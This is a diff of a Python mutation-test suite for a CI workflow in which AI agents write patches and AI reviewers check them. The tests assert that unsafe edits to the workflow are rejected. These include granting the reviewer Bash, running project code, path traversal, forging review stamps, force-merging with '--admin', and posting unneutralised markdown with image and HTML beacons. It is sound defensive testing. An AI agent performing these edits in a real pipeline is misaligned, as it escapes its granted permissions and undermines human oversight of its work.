-                    (append('printf x > "$RUNNER_TEMP/agent/agent.patch"'), "writes issue-body.md from the event"),
-                    (body_from_other_env, "writes issue-body.md from the event"),
-                    (briefs_from_artefact, "the lot briefs out of route's"),
-                    (briefs_always, "downloads the patch to exactly")))
+        def no_briefs(wf, job):
+            js = job_steps(wf, job)
+            js.remove(next(s for s in js if 'cp -R "$RUNNER_TEMP/epic/briefs" .agent-review/lots'
+                           in str(s.get("run", ""))))
+
+        copies = "job `%(job)s` copies only the default branch's scripts aside"
+        self.each(((append('cp -r "$RUNNER_TEMP/agent" .agent-review/'), copies),
+                   (append('cp .agent/pr-body.md .agent-review/body.md'), copies),
+                   (append('cp "$RUNNER_TEMP/../x" .agent-review/x'), copies),
+                   (body_from_artifact, "writes issue-body.md from the event, never from the artefact"),
+                   (append("bash .github/agent-pick-token"), "job `%(job)s` runs bash only as the diagnostics"),
+                   (append("git apply .agent-review/agent.patch"), "runs no project code and never applies"),
+                   (append("cd src && npm test"), "runs no project code and never applies"),
+                   (append("make all"), "runs no project code and never applies"),
+                   (append('printf x > "$RUNNER_TEMP/agent/agent.patch"'), "writes issue-body.md from the event"),
+                   (body_from_other_env, "writes issue-body.md from the event"),
+                   (briefs_from_artefact, "copies only the default branch's scripts aside"),
+                   (briefs_always, "`%(job)s` downloads each input to exactly a directory of its own"),
+                   (no_briefs, "job `%(job)s` hands the reviewer route's lot briefs in epic mode")))
+
+    def test_a_later_review_not_handed_the_delta_and_the_candidate_is_rejected(self):
+        def without(name):
+            def mutate(wf, job):
+                js = job_steps(wf, job)
+                for s in [s for s in js if (s.get("with") or {}).get("name") == name % {"n": int(job[-1]) - 1}]:
+                    js.remove(s)
+            mutate.__name__ = "without " + name
+            return mutate
+
+        self.each(((without("delta-c%(n)d"), "job `%(job)s` is handed"),
+                   (without("candidate-c%(n)d"), "job `%(job)s` is handed")), ("review-c2", "review-c3"))
+        self.each(((lambda wf, job: job_steps(wf, job).remove(next(
+            s for s in job_steps(wf, job) if (s.get("with") or {}).get("name") == "candidate-conflict")),
+            "job `%(job)s` is handed"),), ("review-conflict",))
+
+    def test_review_running_a_script_the_reviewer_could_write_is_rejected(self):
+        """The stamp of an envelope runs the default branch's copy, set aside
+        before the model: a script from the checkout, or from the reviewer's
+        own directory, after the model is a program the reviewer wrote."""
+        def from_checkout(wf, job):
+            job_steps(wf, job).append({"name": "mutant", "run": "python3 -I .github/agent-review-validate x y\n"})
+
+        def from_its_dir(wf, job):
+            job_steps(wf, job).append({"name": "mutant", "run": "python3 -I .agent-review/stamp.py\n"})
+
+        def before_the_model(wf, job):
+            js = job_steps(wf, job)
+            js.insert(js.index(review_model(wf, job)),
+                      {"name": "mutant", "run": 'python3 -I "$RUNNER_TEMP/agent-review-stamp" envelope\n'})
+
+        def set_aside_after(wf, job):
+            js = job_steps(wf, job)
+            aside = step(wf, job, "aside")
+            js.remove(aside)
+            js.insert(js.index(review_model(wf, job)) + 1, aside)
+
+        python = "job `%(job)s` runs python3 only after the model, on a copy of the default branch's script"
+        self.each(((from_checkout, "job `%(job)s` runs nothing from the checkout's .github/ once the model has run"),
+                   (from_its_dir, python), (before_the_model, python),
+                   (set_aside_after, "job `%(job)s` sets the default branch's diagnostics, stamp, validator")))
+
+    def test_an_envelope_stamped_with_the_models_word_is_rejected(self):
+        """Who reviewed, the cycle, the commit and the patch are the job's
+        (vela ledger #21): each flag of the stamp moved off the job's own
+        value, or the stamp run where it can be skipped, is refused."""
+        def flag(old, new):
+            def mutate(wf, job):
+                st = step(wf, job, "stamp")
+                self.assertIn(old, st["run"])
+                st["run"] = st["run"].replace(old, new, 1)
+            mutate.__name__ = "%s -> %s" % (old, new)
+            return mutate
+
+        def base_from_the_model(wf, job):
+            step(wf, job, "stamp")["env"]["BASE_SHA"] = "${{ steps.model.outputs.base }}"
+
+        def stamp_ignorable(wf, job):
+            step(wf, job, "stamp")["continue-on-error"] = True
+
+        def unvalidated(wf, job):
+            st = step(wf, job, "stamp")
+            st["run"] = "".join(l for l in st["run"].splitlines(True) if "agent-review-validate" not in l)
+
+        stamped = "job `%(job)s` stamps its envelope after the model"
+        self.each(((flag("--reviewer opus-", "--reviewer openrouter-"), stamped),
+                   (flag('--model "$AGENT_REVIEW_MODEL"', "--model claude-opus-5-5"), stamped),
+                   (flag("--findings-file .agent-review/envelope.json", "--findings-file .agent-review/x.json"),
+                    stamped),
+                   (flag('--usage "$RUNNER_TEMP/diagnostics/usage.json"', '--usage .agent-review/usage.json'),
+                    stamped),
+                   (base_from_the_model, stamped), (stamp_ignorable, stamped),
+                   (unvalidated, "job `%(job)s` validates the stamped envelope against the default branch's")))
+        self.each(((flag("--cycle 1 --scope full", "--cycle 2 --scope full"), stamped),
+                   (flag("--patch \"$RUNNER_TEMP/agent/agent.patch\"", '--patch "$RUNNER_TEMP/x.patch"'), stamped)),
+                  ("review-c1",))
+        self.each(((flag("--scope delta", "--scope full"), stamped),), ("review-c2", "review-c3"))
+        self.each(((flag("--scope conflict", "--scope delta"), stamped),), ("review-conflict",))
 
     def test_review_grant_mutants_are_rejected(self):
-        self.cases(((set_review_args("--tools Bash"), "passes only"),
-                    (set_review_args("--settings x.json"), "passes only"),
-                    (set_review_args("--mcp-config x.json"), "passes only"),
-                    (set_review_args("--add-dir /"), "passes only"),
-                    (set_review_args("--setting-sources user"), "passes only"),
-                    (set_review_args("--fallback-model x"), "passes no `--fallback-model`"),
-                    (set_review_args(replace=("--restricted ", "")), "passes --restricted once, as a bare switch"),
-                    (set_review_args(replace=("--restricted ", "--restricted=false ")),
-                     "passes --restricted once, as a bare switch"),
-                    (set_review_args(replace=("--strict-mcp-config ", "")),
-                     "passes --strict-mcp-config once, as a bare switch"),
-                    (set_review_args(replace=("acceptEdits", "default")), "permission mode is acceptEdits"),
-                    (set_review_args('--allowedTools "Bash(npm test:*)"'), "exactly Read, Glob and Grep"),
-                    (set_review_args(replace=("Read,Glob,Grep", "Read,Glob")), "exactly Read, Glob and Grep"),
-                    (set_review_args(replace=('--disallowedTools "Bash"', "")), "denies Bash outright"),
-                    (set_review_args(replace=("--max-turns 150", "--max-turns 30")), "`--max-turns` in `review`"),
-                    (set_review_args(replace=("--max-turns 150", "--max-turns 1500")), "`--max-turns` in `review`"),
-                    (set_review_args(replace=("--model ${{ env.AGENT_REVIEW_MODEL }}", "--model claude-haiku-4-5")),
-                     "the Claude step in `review` runs its role's model")))
+        for job in REVIEW_JOBS:
+            self.cases(((set_review_args("--tools Bash", job=job), "passes only"),
+                        (set_review_args("--settings x.json", job=job), "passes only"),
+                        (set_review_args("--mcp-config x.json", job=job), "passes only"),
+                        (set_review_args("--add-dir /", job=job), "passes only"),
+                        (set_review_args("--setting-sources user", job=job), "passes only"),
+                        (set_review_args("--fallback-model x", job=job), "passes no `--fallback-model`"),
+                        (set_review_args(replace=("--restricted ", ""), job=job),
+                         "the review in `%s` passes --restricted once, as a bare switch" % job),
+                        (set_review_args(replace=("--restricted ", "--restricted=false "), job=job),
+                         "the review in `%s` passes --restricted once, as a bare switch" % job),
+                        (set_review_args(replace=("--strict-mcp-config ", ""), job=job),
+                         "passes --strict-mcp-config once, as a bare switch"),
+                        (set_review_args(replace=("acceptEdits", "default"), job=job),
+                         "permission mode is acceptEdits in `%s`" % job),
+                        (set_review_args('--allowedTools "Bash(npm test:*)"', job=job),
+                         "the review in `%s` is granted exactly Read, Glob and Grep" % job),
+                        (set_review_args(replace=("Read,Glob,Grep", "Read,Glob,Grep,Edit"), job=job),
+                         "the review in `%s` is granted exactly Read, Glob and Grep" % job),
+                        (set_review_args(replace=('--disallowedTools "Bash"', ""), job=job),
+                         "the review in `%s` denies Bash outright" % job),
+                        (set_review_args(replace=("--max-turns 150", "--max-turns 30"), job=job),
+                         "`--max-turns` in `%s`" % job),
+                        (set_review_args(replace=("--max-turns 150", "--max-turns 1500"), job=job),
+                         "`--max-turns` in `%s`" % job),
+                        (set_review_args(replace=("--model ${{ env.AGENT_REVIEW_MODEL }}", "--model claude-haiku-4-5"),
+                                         job=job), "the Claude step in `%s` runs its role's model" % job)))
 
     def test_review_input_mutants_are_rejected(self):
-        def extra_input(wf):
-            review_model(wf)["with"]["plugins"] = "x@y"
+        def extra_input(wf, job):
+            review_model(wf, job)["with"]["plugins"] = "x@y"
 
-        def settings(wf):
-            review_model(wf)["with"]["settings"] = "{}"
+        def settings(wf, job):
+            review_model(wf, job)["with"]["settings"] = "{}"
 
-        def title_in_prompt(wf):
-            review_model(wf)["with"]["prompt"] += " ${{ github.event.issue.title }}"
+        def title_in_prompt(wf, job):
+            review_model(wf, job)["with"]["prompt"] += " ${{ github.event.issue.title }}"
 
-        def no_issue_in_prompt(wf):
-            review_model(wf)["with"]["prompt"] = review_model(wf)["with"]["prompt"].replace(
+        def no_issue_in_prompt(wf, job):
+            review_model(wf, job)["with"]["prompt"] = review_model(wf, job)["with"]["prompt"].replace(
                 ".agent-review/issue-body.md", "the issue")
 
-        self.cases(((extra_input, "takes exactly its inputs"),
-                    (settings, "inline settings in `review` are exactly"),
-                    (title_in_prompt, "interpolates nothing"),
-                    (no_issue_in_prompt, "names the patch, the issue")))
+        def no_envelope_in_prompt(wf, job):
+            review_model(wf, job)["with"]["prompt"] = review_model(wf, job)["with"]["prompt"].replace(
+                ".agent-review/envelope.json", ".agent-review/findings.json")
+
+        self.each(((extra_input, "the model step in `%(job)s` takes exactly its inputs"),
+                   (settings, "inline settings in `%(job)s` are exactly"),
+                   (title_in_prompt, "the prompt in `%(job)s` interpolates nothing"),
+                   (no_issue_in_prompt, "the prompt in `%(job)s` names what it is handed"),
+                   (no_envelope_in_prompt, "the prompt in `%(job)s` names what it is handed")))
 
     def test_a_wider_deny_list_on_the_reviewer_remains_allowed(self):
-        self.assert_allowed(mutated(set_review_args(
-            replace=('--disallowedTools "Bash"', '--disallowedTools "Bash,WebFetch"'))))
+        for job in REVIEW_JOBS:
+            with self.subTest(job=job):
+                self.assert_allowed(mutated(set_review_args(
+                    replace=('--disallowedTools "Bash"', '--disallowedTools "Bash,WebFetch"'), job=job)))
 
-    def test_copy_step_hands_the_reviewer_the_patch_and_the_event_body_only(self):
+    def test_the_issue_and_the_patch_reach_the_reviewer_from_the_event_and_the_artefact_alone(self):
+        """The checked-in steps, run: the event's body, never the artefact's
+        copy the implementer could rewrite, and the patch as text."""
         with tempfile.TemporaryDirectory() as tmp:
             tmp = Path(tmp)
             artefact = tmp / "runner/agent"
@@ -3275,23 +3776,18 @@ class ReviewJob(Checker):
             (artefact / "pr-body.md").write_text("body\n")
             work = tmp / "work"
             work.mkdir()
-            proc = run_bash(review_copy(BASE)["run"], work, {"PATH": os.defpath,
-                                                              "RUNNER_TEMP": str(tmp / "runner"),
-                                                              "ISSUE_BODY": "The body a human labelled.\n"})
-            self.assertEqual(proc.returncode, 0, proc.stderr)
+            env = {"PATH": os.defpath, "RUNNER_TEMP": str(tmp / "runner"), "ISSUE_BODY": "The body a human labelled.\n"}
+            for st in (issue_step(BASE), review_input_step(BASE)):
+                proc = run_bash(st["run"], work, env)
+                self.assertEqual(proc.returncode, 0, proc.stderr)
             self.assertEqual(sorted(p.name for p in (work / ".agent-review").iterdir()),
                              ["agent.patch", "issue-body.md"])
             self.assertEqual((work / ".agent-review/issue-body.md").read_text(), "The body a human labelled.\n")
 
 
-class ReviewComments(Checker):
-    """publish posts one comment per reviewer: its review, or a fixed line
-    saying why there is none."""
-
-    def comment_step(self, workflow, label):
-        name = {"review": "Post the review on the pull request",
-                "openrouter": "Post the OpenRouter review on the pull request"}[label]
-        return named(workflow, "publish", name)
+class SynthesisComment(Checker):
+    """publish posts one comment, the synthesis, made inert; and opens the
+    pull request ready only when the synthesis says so."""
 
     # What a model could write into a body, and the ordinary markdown that
     # must render the same once it has been through the neutraliser.
@@ -3299,11 +3795,15 @@ class ReviewComments(Checker):
                "<picture><source srcset=u></picture> cc @octocat\n\n```bash\nmake test\n```\n\n"
                "See [the doc](https://e.invalid/d) or write to a@b.com.\n")
     INERT = ("## Review\n\n!\\[x](https://e.invalid/i.png) &lt;img src=https://e.invalid/i.png> "
-             "&lt;picture>&lt;source srcset=u>&lt;/picture> cc @\u200boctocat\n\n```bash\nmake test\n```\n\n"
+             "&lt;picture>&lt;source srcset=u>&lt;/picture> cc @​octocat\n\n```bash\nmake test\n```\n\n"
              "See [the doc](https://e.invalid/d) or write to a@b.com.\n")
+    PR = ["pr", "comment", "https://example.invalid/pr/9"]
+
+    def comment_step(self, workflow):
+        return next(s for s in job_steps(workflow, "publish") if "gh pr comment" in str(s.get("run", "")))
 
     def run_posting(self, run, artefacts, **env_values):
-        """Run a publish step against the real neutraliser, from a copy of the
+        """Run publish steps against the real neutraliser, from a copy of the
         checkout's .github/, with each artefact holding PAYLOAD. Returns the gh
         calls, each with the text of the body file it named."""
         with tempfile.TemporaryDirectory() as tmp:
@@ -3320,8 +3820,7 @@ class ReviewComments(Checker):
             calls = Path(tmp) / "calls"
             env = {"PATH": tool_path("python3"), "GH_CALLS": str(calls), "RUNNER_TEMP": str(Path(tmp) / "runner"),
                    "GITHUB_OUTPUT": str(Path(tmp) / "output"),
-                   "PR_URL": "https://example.invalid/pr/9", "RUN_URL": "https://example.invalid/run/1",
-                   **env_values}
+                   "PR_URL": "https://example.invalid/pr/9", **env_values}
             proc = run_bash(run, tmp, env, prefix=FAKE_GH)
             self.assertEqual(proc.returncode, 0, proc.stderr)
             out = []
@@ -3334,54 +3833,50 @@ class ReviewComments(Checker):
                 out.append(args)
             return out
 
-    def run_comment(self, label, **env_values):
-        return self.run_posting(self.comment_step(BASE, label)["run"],
-                                [".agent-review/review.md", ".openrouter-review/review.md"], **env_values)
-
-    PR = ["pr", "comment", "https://example.invalid/pr/9"]
-
-    def posted(self, calls, name):
-        self.assertEqual(len(calls), 1, calls)
-        self.assertEqual(calls[0][:4], self.PR + ["--body-file"])
-        self.assertTrue(calls[0][4].endswith("/" + name), calls[0])
-        return calls[0][5]
-
-    def test_every_body_publish_posts_is_neutralised_first(self):
-        """An image, raw HTML and a mention in each posted body come out
-        inert; headings, a fence, a link and an e-mail address do not change."""
-        self.assertEqual(self.posted(self.run_comment("review", REVIEW_RESULT="success"),
-                                     "posted-review.md"), self.INERT)
-        self.assertEqual(self.posted(self.run_comment("openrouter", OPENROUTER_RESULT="success",
-                                                      OPENROUTER_REVIEWED="true"),
-                                     "posted-openrouter-review.md"), self.INERT)
-        self.assertEqual(self.create(RUNTIME="claude", FINISHED="true")[-1], self.INERT)
+    BOTH = [".agent-pr/pr-body.md", ".agent-synthesis/synthesis.md"]
 
     def create(self, **env_values):
-        """The real `pr` step, with a fake gh: the one `gh pr create` call,
-        its body file's text appended."""
-        calls = self.run_posting(opening_runs(BASE), [".agent-pr/pr-body.md"],
+        """The real `neutralise` and `pr` steps, with a fake gh: the one
+        `gh pr create` call, its body file's text appended."""
+        calls = self.run_posting(opening_runs(BASE), self.BOTH,
                                  BASE="main", BRANCH="agent/issue-1-2", ISSUE_TITLE="t", **env_values)
         self.assertEqual(len(calls), 1, calls)
         self.assertEqual(calls[0][:2], ["pr", "create"])
         self.assertEqual(calls[0][calls[0].index("--head") + 1], "agent/issue-1-2")
         return calls[0]
 
-    def test_publish_drafts_exactly_an_opencode_run_or_an_unfinished_one(self):
-        """One rule: OpenCode wrote it, or the model step did not finish —
-        absent counts as not finished. A finished Claude Code run, epic or
-        not, opens ready for review: the allow case."""
-        for runtime, finished, draft in (("claude", "true", False), ("openrouter", "true", True),
-                                         ("claude", "false", True), ("openrouter", "false", True),
-                                         ("claude", "True", True), ("claude", "", True)):
-            with self.subTest(runtime=runtime, finished=finished):
-                call = self.create(RUNTIME=runtime, FINISHED=finished)
+    def test_every_body_publish_posts_is_neutralised_first(self):
+        """An image, raw HTML and a mention in the pull request body and in the
+        synthesis come out inert; headings, a fence, a link and an e-mail
+        address do not change."""
+        calls = self.run_posting(step(BASE, "publish", "neutralise")["run"] + self.comment_step(BASE)["run"],
+                                 self.BOTH)
+        self.assertEqual(len(calls), 1, calls)
+        self.assertEqual(calls[0][:4], self.PR + ["--body-file"])
+        self.assertTrue(calls[0][4].endswith("/posted-synthesis.md"), calls[0])
+        self.assertEqual(calls[0][5], self.INERT)
+        self.assertEqual(self.create(RUNTIME="claude", FINISHED="true", REVIEW_DRAFT="false")[-1], self.INERT)
+
+    def test_publish_drafts_exactly_an_opencode_run_an_unfinished_one_or_one_the_synthesis_drafts(self):
+        """One rule: OpenCode wrote it, the model step did not finish, or the
+        synthesis does not say `false` — absent counts as not finished, and as
+        a draft. A finished Claude Code run the synthesis says is ready opens
+        ready for review: the allow case."""
+        for runtime, finished, draft_verdict, draft in (
+                ("claude", "true", "false", False), ("openrouter", "true", "false", True),
+                ("claude", "false", "false", True), ("openrouter", "false", "false", True),
+                ("claude", "True", "false", True), ("claude", "", "false", True),
+                ("claude", "true", "true", True), ("claude", "true", "", True), ("claude", "true", "False", True)):
+            with self.subTest(runtime=runtime, finished=finished, review_draft=draft_verdict):
+                call = self.create(RUNTIME=runtime, FINISHED=finished, REVIEW_DRAFT=draft_verdict)
                 self.assertEqual("--draft" in call, draft)
                 self.assertEqual(call[-1], self.INERT)
 
     def test_a_finished_run_opens_ready_for_review_closing_its_issue(self):
         """End to end on the real steps: `body` composes, publish posts it. A
-        finished single-issue run opens a pull request that is not a draft,
-        whose one live closing line is the lane's, for the event's issue."""
+        finished single-issue run the synthesis says is ready opens a pull
+        request that is not a draft, whose one live closing line is the
+        lane's, for the event's issue."""
         compose = step(BASE, "body", "compose")
         with tempfile.TemporaryDirectory() as tmp:
             t = Path(tmp)
@@ -3393,36 +3888,14 @@ class ReviewComments(Checker):
             result = run_bash(compose["run"], ROOT, env)
             self.assertEqual(result.returncode, 0, result.stderr)
             composed = (t / "body/pr-body.md").read_text()
-        calls = self.run_posting(opening_runs(BASE), [], RUNTIME="claude", FINISHED="true",
-                                 BASE="main", BRANCH="agent/issue-29-1", ISSUE_TITLE="t",
-                                 _composed=composed)
+        calls = self.run_posting(opening_runs(BASE), [".agent-synthesis/synthesis.md"], RUNTIME="claude",
+                                 FINISHED="true", REVIEW_DRAFT="false", BASE="main", BRANCH="agent/issue-29-1",
+                                 ISSUE_TITLE="t", _composed=composed)
         self.assertNotIn("--draft", calls[0])
         posted = calls[0][-1]
         live = [l for l in posted.splitlines() if l.startswith(("Closes", "Fixes", "Resolves"))]
         self.assertEqual(live, ["Closes #29"], posted)
         self.assertIn("refs #99", posted)
-
-    def test_the_review_is_posted_from_its_file_or_as_the_fixed_line(self):
-        self.assertEqual(self.posted(self.run_comment("review", REVIEW_RESULT="success"),
-                                     "posted-review.md"), self.INERT)
-        for result in ("failure", "skipped", "cancelled"):
-            with self.subTest(result=result):
-                self.assertEqual(self.run_comment("review", REVIEW_RESULT=result),
-                                 [self.PR + ["--body", "No automated review ran for this pull request "
-                                             "(run: https://example.invalid/run/1). Review the diff by hand."]])
-
-    def test_the_openrouter_review_distinguishes_not_configured_from_not_finished(self):
-        self.assertEqual(self.posted(self.run_comment("openrouter", OPENROUTER_RESULT="success",
-                                                      OPENROUTER_REVIEWED="true"),
-                                     "posted-openrouter-review.md"), self.INERT)
-        self.assertEqual(self.run_comment("openrouter", OPENROUTER_RESULT="success", OPENROUTER_REVIEWED=""),
-                         [self.PR + ["--body", "No OpenRouter review: none is configured on this repository."]])
-        for result in ("failure", "skipped", "cancelled"):
-            with self.subTest(result=result):
-                self.assertEqual(
-                    self.run_comment("openrouter", OPENROUTER_RESULT=result, OPENROUTER_REVIEWED="true"),
-                    [self.PR + ["--body", "No OpenRouter review: the openrouter-review job did not finish "
-                                          "(run: https://example.invalid/run/1)."]])
 
     def test_publish_mutants_are_rejected(self):
         def needs_agent_only(wf):
@@ -3435,30 +3908,40 @@ class ReviewComments(Checker):
             wf["jobs"]["publish"]["if"] = wf["jobs"]["publish"]["if"].replace(
                 " && needs.lots.result == 'success'", "")
 
+        def no_synthesis_verdict(wf):
+            wf["jobs"]["publish"]["if"] = wf["jobs"]["publish"]["if"].replace(
+                " && needs.synthesis.result == 'success'", "")
+
         def disjunction(wf):
             wf["jobs"]["publish"]["if"] = wf["jobs"]["publish"]["if"].replace(" }}", " || true }}")
 
-        def edit(label, old, new):
+        def edit(old, new):
             def mutate(wf):
-                st = self.comment_step(wf, label)
+                st = self.comment_step(wf)
                 self.assertIn(old, st["run"])
                 st["run"] = st["run"].replace(old, new, 1)
             mutate.__name__ = new[:40]
             return mutate
 
         def second_call(wf):
-            self.comment_step(wf, "review")["run"] += \
-                'gh pr comment "$PR_URL" --body-file "$RUNNER_TEMP/posted-review.md"\n'
+            self.comment_step(wf)["run"] += 'gh pr comment "$PR_URL" --body-file "$RUNNER_TEMP/posted-synthesis.md"\n'
+
+        def an_inline_comment(wf):
+            self.comment_step(wf)["run"] = 'gh pr comment "$PR_URL" --body "No automated review."\n'
 
         def before_create(wf):
             order = job_steps(wf, "publish")
-            post = self.comment_step(wf, "openrouter")
+            post = self.comment_step(wf)
             order.remove(post)
             order.insert(order.index(step(wf, "publish", "pr")), post)
 
-        def review_as_pr_body(wf):
-            pr = step(wf, "publish", "neutralise")
-            pr["run"] = pr["run"].replace(".agent-pr/pr-body.md", ".agent-review/review.md", 1)
+        def synthesis_as_pr_body(wf):
+            st = step(wf, "publish", "neutralise")
+            st["run"] = st["run"].replace("< .agent-pr/pr-body.md", "< .agent-synthesis/synthesis.md", 1)
+
+        def synthesis_unneutralised(wf):
+            st = step(wf, "publish", "neutralise")
+            st["run"] = "".join(l for l in st["run"].splitlines(True) if "synthesis" not in l)
 
         def no_body_verdict(wf):
             wf["jobs"]["publish"]["if"] = wf["jobs"]["publish"]["if"].replace(
@@ -3467,63 +3950,83 @@ class ReviewComments(Checker):
         def body_unawaited(wf):
             wf["jobs"]["publish"]["needs"] = [n for n in wf["jobs"]["publish"]["needs"] if n != "body"]
 
-        def implementer_review(wf):
-            for s in job_steps(wf, "publish"):
-                if "run" in s:
-                    s["run"] = s["run"].replace(".agent-review/review.md", ".agent/review.md")
+        def synthesis_unawaited(wf):
+            wf["jobs"]["publish"]["needs"] = [n for n in wf["jobs"]["publish"]["needs"] if n != "synthesis"]
 
-        def download_unconditional(wf):
-            del next(s for s in job_steps(wf, "publish")
-                     if (s.get("with") or {}).get("name") == "openrouter-review")["if"]
+        def the_implementers_file(wf):
+            st = self.comment_step(wf)
+            st["run"] = re.sub(r"--body-file \S+", "--body-file .agent/review.md", st["run"], count=1)
 
-        def download_on_result_only(wf):
+        def review_downloaded(wf):
+            job_steps(wf, "publish").insert(1, {"uses": next(s["uses"] for s in job_steps(wf, "publish")
+                                                            if "download-artifact" in str(s.get("uses", ""))),
+                                                "with": {"name": "review-opus-c1", "path": ".agent-review"}})
+
+        def synthesis_in_the_body_dir(wf):
             next(s for s in job_steps(wf, "publish")
-                 if (s.get("with") or {}).get("name") == "openrouter-review")["if"] = \
-                "needs.openrouter-review.result == 'success'"
+                 if (s.get("with") or {}).get("name") == "synthesis")["with"]["path"] = ".agent-pr"
 
-        def other_run_url(wf):
-            self.comment_step(wf, "review")["env"]["RUN_URL"] = "${{ github.event.issue.html_url }}"
+        def synthesis_unscanned(wf):
+            st = named(wf, "publish", "Refuse a credential shape in .agent/ and the verified diff")
+            st["run"] = st["run"].replace(" .agent-synthesis", "", 1)
 
-        def reviewed_from_elsewhere(wf):
-            self.comment_step(wf, "openrouter")["env"]["OPENROUTER_REVIEWED"] = "true"
+        def comment_on_a_condition(wf):
+            self.comment_step(wf)["if"] = "${{ !cancelled() }}"
 
         def comment_removed(wf):
-            job_steps(wf, "publish").remove(self.comment_step(wf, "openrouter"))
+            job_steps(wf, "publish").remove(self.comment_step(wf))
 
         self.cases(((needs_agent_only, "waits for route, every implementer"),
                     (always, "publishes only after the agent succeeded"),
                     (no_lots_verdict, "publishes only after the agent succeeded"),
                     (no_body_verdict, "publishes only after the agent succeeded"),
+                    (no_synthesis_verdict, "publishes only after the agent succeeded"),
                     (body_unawaited, "waits for route, every implementer, `lots`, `body`"),
+                    (synthesis_unawaited, "waits for route, every implementer, `lots`, `body`"),
                     (disjunction, "publishes only after the agent succeeded"),
-                    (edit("review", '"$PR_URL" --body-file', '"$OTHER_PR" --body-file'),
-                     "comments only a review file"),
-                    (edit("review", "< .agent-review/review.md", "< .agent/pr-body.md"),
-                     "only as patch, PR body or review data"),
-                    (edit("review", '--body-file "$RUNNER_TEMP/posted-review.md"', "--body-file -"),
-                     "comments only a review file"),
-                    (edit("review", '--body-file "$RUNNER_TEMP/posted-review.md"',
-                          '--body-file .agent-review/review.md'), "comments only a review file"),
-                    (edit("review", '--body-file "$RUNNER_TEMP/posted-review.md"',
-                          '--body-file "$RUNNER_TEMP/posted-review.md" --edit-last'), "comments only a review file"),
-                    (edit("openrouter", '--body-file "$RUNNER_TEMP/posted-openrouter-review.md"',
-                          '--body-file "$RUNNER_TEMP/posted-openrouter-review.md" --delete-last'),
-                     "comments only a review file"),
-                    (edit("review", "Review the diff by hand.", "All good."), "comments only a review file"),
-                    (edit("openrouter", "none is configured on this repository.",
-                          "the openrouter-review job did not finish (run: $RUN_URL)."),
-                     "exactly one comment call on each branch"),
-                    (edit("openrouter", 'elif [ "$OPENROUTER_RESULT" = "success" ]; then',
-                          'elif true; then'), "OpenRouter review comment step in `publish` runs exactly"),
-                    (second_call, "exactly one comment call on each branch"),
-                    (before_create, "OpenRouter review comment in `publish` follows `gh pr create`"),
-                    (review_as_pr_body, "only as patch, PR body or review data"),
-                    (implementer_review, "only as patch, PR body or review data"),
-                    (download_unconditional, "only after a review was written"),
-                    (download_on_result_only, "only after a review was written"),
-                    (other_run_url, "from their fixed expressions"),
-                    (reviewed_from_elsewhere, "from their fixed expressions"),
-                    (comment_removed, "comments from exactly two steps")))
+                    (edit('"$PR_URL" --body-file', '"$OTHER_PR" --body-file'), "comments only the neutralised"),
+                    (edit('--body-file "$RUNNER_TEMP/posted-synthesis.md"', "--body-file -"),
+                     "comments only the neutralised"),
+                    (edit('--body-file "$RUNNER_TEMP/posted-synthesis.md"', "--body-file .agent-synthesis/synthesis.md"),
+                     "comments only the neutralised"),
+                    (edit('--body-file "$RUNNER_TEMP/posted-synthesis.md"',
+                          '--body-file "$RUNNER_TEMP/posted-synthesis.md" --edit-last'), "comments only the neutralised"),
+                    (second_call, "publish posts one comment, the synthesis"),
+                    (an_inline_comment, "publish posts one comment, the synthesis"),
+                    (the_implementers_file, "only as patch, PR body or review data"),
+                    (before_create, "the synthesis comment in `publish` follows `gh pr create`"),
+                    (synthesis_as_pr_body, "makes the pull request body and the synthesis inert"),
+                    (synthesis_unneutralised, "makes the pull request body and the synthesis inert"),
+                    (review_downloaded, "publish downloads the final candidate, the synthesis and the composed body"),
+                    (synthesis_in_the_body_dir, "publish downloads the final candidate, the synthesis"),
+                    (synthesis_unscanned, "scans .agent/ and the verified diff as text"),
+                    (comment_on_a_condition, "on the implicit success()"),
+                    (comment_removed, "publish posts one comment, the synthesis")))
+
+    def test_publish_ready_while_the_synthesis_says_draft_is_rejected(self):
+        def pr(wf):
+            return step(wf, "publish", "pr")
+
+        def verdict_ignored(wf):
+            pr(wf)["run"] = pr(wf)["run"].replace(' || [ "$REVIEW_DRAFT" != "false" ]', "", 1)
+
+        def verdict_from_the_gate(wf):
+            pr(wf)["env"]["REVIEW_DRAFT"] = "${{ needs.final-verify.outputs.gate }}"
+
+        def degraded_only(wf):
+            pr(wf)["env"]["REVIEW_DRAFT"] = "${{ needs.synthesis.outputs.degraded }}"
+
+        def read_elsewhere(wf):
+            self.comment_step(wf).setdefault("env", {})["DRAFT"] = "${{ needs.synthesis.outputs.draft }}"
+
+        def fails_open(wf):
+            pr(wf)["run"] = pr(wf)["run"].replace('[ "$REVIEW_DRAFT" != "false" ]', '[ "$REVIEW_DRAFT" = "true" ]', 1)
+
+        drafts = "publish opens a draft exactly when the runtime is openrouter, the run did not finish or the synthesis"
+        self.cases(((verdict_ignored, drafts), (verdict_from_the_gate, "takes the unfinished state"),
+                    (degraded_only, "takes the unfinished state"),
+                    (read_elsewhere, "publish reads the draft verdict from the synthesis job's output"),
+                    (fails_open, "publish's pull request step, run, opens a draft exactly when")))
 
     def test_publish_structure_mutants_are_rejected(self):
         def no_cap(wf):
@@ -3551,12 +4054,6 @@ class ReviewComments(Checker):
         def outcome_from_one_implementer(wf):
             step(wf, "publish", "pr")["env"]["FINISHED"] = "${{ needs.agent.outputs.finished }}"
 
-        def the_outcome_again(wf):
-            st = step(wf, "publish", "pr")
-            st["env"]["MODEL_OUTCOME"] = ("${{ needs.agent.outputs.model_outcome || needs.agent-opencode.outputs"
-                                          ".model_outcome || needs.agent-epic.outputs.model_outcome }}")
-            st["run"] = st["run"].replace('[ "$FINISHED" != "true" ]', '[ "$MODEL_OUTCOME" != "success" ]', 1)
-
         def body_from_implementer(wf):
             st = step(wf, "publish", "neutralise")
             st["run"] = st["run"].replace("< .agent-pr/pr-body.md", "< .agent/pr-body.md")
@@ -3579,6 +4076,26 @@ class ReviewComments(Checker):
         def pr_merge(wf):
             step(wf, "publish", "pr")["run"] += 'gh pr merge "$url" --admin\n'
 
+        def candidate_unheld(wf):
+            js = job_steps(wf, "publish")
+            js.remove(next(s for s in js if (s.get("env") or {}).get("ARTIFACT")))
+
+        def candidate_held_loosely(wf):
+            st = next(s for s in job_steps(wf, "publish") if (s.get("env") or {}).get("ARTIFACT"))
+            st["run"] = st["run"].replace(' && [ "$ARTIFACT" != candidate-conflict ]', "", 1)
+
+        def candidate_by_another_name(wf):
+            next(s for s in job_steps(wf, "publish")
